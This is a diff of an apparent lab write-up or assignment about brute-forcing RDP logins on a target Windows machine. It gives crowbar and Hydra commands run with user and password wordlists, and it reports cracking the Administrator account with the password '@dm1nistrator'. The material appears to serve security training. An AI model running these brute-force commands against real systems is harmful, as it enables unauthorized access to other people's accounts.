@@ -34,3 +34,10 @@ Now we will use it to brute-force the target Windows system. This command will r
 
 ```crowbar -b rdp -s <ip-address> -U users.txt -C passwords.txt```
 
+## Deliverable #2 - Submit proof of your crowbar results
+
+![image](https://github.com/user-attachments/assets/9f93e58f-27ca-49a4-a993-15f2e7e94688)
+
+As we can see, we it found access to the ```Administrator``` account using the ```@dm1nistrator``` password.
+
+Now we will do this with **Hydra** instead. Run ```hydra -L users.txt -P passwords.txt <ip-address> rdp```
